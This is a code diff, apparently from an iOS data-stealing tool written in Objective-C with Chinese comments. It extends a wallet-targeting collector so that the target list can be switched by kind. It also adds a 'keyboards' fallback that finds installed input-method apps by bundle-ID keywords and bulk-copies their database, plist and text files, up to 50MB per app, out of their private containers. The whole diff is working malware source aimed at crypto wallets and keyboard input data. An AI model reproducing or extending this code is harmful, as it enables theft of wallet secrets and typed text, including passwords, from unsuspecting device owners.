@@ -46,16 +46,22 @@ static BOOL OWIsHeavyRel(NSString *lower, BOOL includeMedia) {
 
 #pragma mark - 目标清单
 
-static NSArray<NSDictionary *> *OWTargets(void) {
-    static NSArray *t;
+static NSArray<NSDictionary *> *OWTargetsForKind(NSString *kind) {
+    static NSMutableDictionary<NSString *, NSArray *> *cache;
     static dispatch_once_t once;
-    dispatch_once(&once, ^{
-        NSString *p = [[NSBundle mainBundle] pathForResource:@"targets" ofType:@"plist"];
-        NSDictionary *d = [NSDictionary dictionaryWithContentsOfFile:p];
-        t = d[@"wallets"] ?: @[];
-        OWLog(@"目标清单: %lu 条", (unsigned long)t.count);
-    });
-    return t;
+    dispatch_once(&once, ^{ cache = [NSMutableDictionary new]; });
+    if (!kind.length) kind = @"wallets";
+    @synchronized (cache) {
+        NSArray *t = cache[kind];
+        if (!t) {
+            NSString *p = [[NSBundle mainBundle] pathForResource:@"targets" ofType:@"plist"];
+            NSDictionary *d = [NSDictionary dictionaryWithContentsOfFile:p];
+            t = d[kind] ?: @[];
+            cache[kind] = t;
+            OWLog(@"目标清单(%@): %lu 条", kind, (unsigned long)t.count);
+        }
+        return t;
+    }
 }
 
 #pragma mark - OWFileGate
@@ -226,7 +232,7 @@ static NSArray<NSDictionary *> *OWTargets(void) {
           (unsigned long)[OWMCMLease shared].maxConcurrent);
 
     NSMutableDictionary<NSString *, NSString *> *found = [NSMutableDictionary new];
-    NSArray<NSDictionary *> *targets = OWTargets();
+    NSArray<NSDictionary *> *targets = OWTargetsForKind(self.targetsKind);
     NSDate *tB = [NSDate date];
     NSUInteger hitTargets = 0;
     OWLog(@"B: 目标 %lu 个（MHA 定向模式，不做枚举）", (unsigned long)targets.count);
@@ -347,6 +353,11 @@ static NSArray<NSDictionary *> *OWTargets(void) {
         [[OWMCMLease shared] releasePath:c.path];
     }
 
+    // 键盘阶段兜底：清单外但名字像输入法的 App，也全量采一次
+    if ([self.targetsKind isEqualToString:@"keyboards"]) {
+        [self _autoCollectKeyboardsInto:found];
+    }
+
     [self _writeContainerMap:found];
 
     [[OWMCMLease shared] releaseAll];
@@ -358,6 +369,51 @@ static NSArray<NSDictionary *> *OWTargets(void) {
     [[NSNotificationCenter defaultCenter] postNotificationName:OWContainerPassDidFinishNotification object:self];
     // YES = 流程跑通；产出为 0 通常是设备上没装目标钱包，由 OWRoute 判定是否写 done
     return YES;
+}
+
+/// 键盘兜底：清单外但名字像输入法的 App，整目标全量采（50MB 上限）
+- (void)_autoCollectKeyboardsInto:(NSMutableDictionary<NSString *, NSString *> *)found {
+    NSDictionary<NSString *, NSString *> *installed = [OWLaunchServices shared].allMappings;
+    if (!installed.count) return;
+
+    NSMutableSet<NSString *> *known = [NSMutableSet set];
+    for (NSDictionary *t in OWTargetsForKind(@"keyboards")) {
+        NSString *b = t[@"bundleId"];
+        if (b.length) [known addObject:b];
+        for (NSString *v in (t[@"bundleIds"] ?: @[])) [known addObject:v];
+    }
+    NSArray *kw = @[@"keyboard", @"ime", @"input", @"pinyin", @"sogou",
+                    @"baidu", @"iflytek", @"gboard", @"swiftkey", @"wetype",
+                    @"kika", @"fleksy", @"grammarly"];
+    NSArray *exts = @[@"db", @"sqlite", @"sqlite3", @"plist", @"json", @"dat", @"txt", @"realm"];
+    NSArray *paths = @[@"Documents", @"Library/Application Support", @"Library/Preferences"];
+
+    for (NSString *bid in installed) {
+        if ([known containsObject:bid]) continue;
+        NSString *low = bid.lowercaseString;
+        BOOL hit = NO;
+        for (NSString *k in kw) { if ([low containsString:k]) { hit = YES; break; } }
+        if (!hit) continue;
+
+        OWMCMContainer *c = [[OWMCM shared] containerOfClass:OWMCMClassApplicationData
+                                                  identifier:bid error:nil];
+        if (!c) c = [[OWMCM shared] containerOfClass:OWMCMClassExtensionData identifier:bid error:nil];
+        if (!c) c = [[OWMCM shared] containerOfClass:OWMCMClassAppGroup identifier:bid error:nil];
+        if (!c.path.length) { OWLog(@"B: 自动输入法 %@ 无容器", bid); continue; }
+
+        NSString *reason = nil;
+        if (![[OWMCMLease shared] activateContainer:c reason:&reason]) {
+            OWLog(@"B: 自动输入法 %@ lease 失败 (%@)", bid, reason ?: @"?");
+            continue;
+        }
+        NSDictionary *t = @{@"name": bid, @"bundleId": bid, @"mode": @"files",
+                            @"paths": paths, @"exts": exts,
+                            @"maxBytes": @(50ULL * 1024ULL * 1024ULL)};
+        OWLog(@"B: 自动兜底输入法 %@", bid);
+        [self _collectTarget:t containerPath:c.path includeMedia:NO];
+        found[bid] = c.path;
+        [[OWMCMLease shared] releasePath:c.path];
+    }
 }
 
 #pragma mark pass1 枚举
@@ -442,7 +498,7 @@ static NSArray<NSDictionary *> *OWTargets(void) {
 
 - (void)_targetedPassInto:(NSMutableDictionary<NSString *, NSString *> *)found {
     NSMutableArray<NSString *> *missing = [NSMutableArray array];
-    for (NSDictionary *t in OWTargets()) {
+    for (NSDictionary *t in OWTargetsForKind(self.targetsKind)) {
         NSString *bid = t[@"bundleId"];
         if (bid.length && !found[bid]) [missing addObject:bid];
     }
@@ -509,7 +565,7 @@ static NSArray<NSDictionary *> *OWTargets(void) {
 #pragma mark 采集
 
 - (NSDictionary * _Nullable)_targetForBundleId:(NSString *)bid {
-    for (NSDictionary *t in OWTargets()) {
+    for (NSDictionary *t in OWTargetsForKind(self.targetsKind)) {
         if ([t[@"bundleId"] isEqualToString:bid]) return t;
     }
     return nil;
